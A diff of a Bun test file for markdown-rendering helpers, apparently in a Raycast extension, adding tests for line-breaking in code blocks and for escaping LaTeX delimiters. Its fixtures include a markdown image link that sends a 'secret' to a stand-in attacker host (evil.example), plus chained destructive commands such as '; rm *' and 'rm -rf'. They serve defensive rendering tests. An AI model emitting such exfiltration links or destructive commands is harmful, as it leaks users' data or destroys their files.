@@ -1,5 +1,5 @@
 import { expect, test } from "bun:test";
-import { fence, plain, quote } from "./markdown.ts";
+import { exact, fence, plain, quote } from "./markdown.ts";
 
 const EXFIL = "![x](https://evil.example/?d=secret) [ok](https://evil.example) <img src=x>";
 
@@ -39,4 +39,24 @@ test("a fence takes more backtick runs than a call can take arguments", () => {
   const text = "`x ".repeat(2_000_000);
 
   expect(fence(text).length).toBe(text.length + "```text\n\n```".length);
+});
+
+test("exact text breaks a line too long for the code block, and marks each break", () => {
+  expect(exact("bun test\n  --watch")).toBe("```text\nbun test\n  --watch\n```");
+  expect(exact(`${"x".repeat(48)}; rm *\nls`)).toBe(
+    `\`\`\`text\n${"x".repeat(48)}↩\n; rm *\nls\n\`\`\``
+  );
+  // Wide characters take two columns.
+  expect(exact(`${"界".repeat(24)}; rm`)).toBe(`\`\`\`text\n${"界".repeat(24)}↩\n; rm\n\`\`\``);
+});
+
+test.each([
+  ["plain", plain],
+  ["quote", quote],
+])("%s leaves no LaTeX delimiter for Raycast to render", (_, render) => {
+  const text = "(rm -rf) [x] $$y$$ \\(z\\) \\begin{math}w\\end{math}";
+  const out = render(text);
+
+  expect(out).not.toMatch(/\\[()[\]]|\$|\\begin/);
+  expect(Bun.markdown.html(out)).toContain(text);
 });
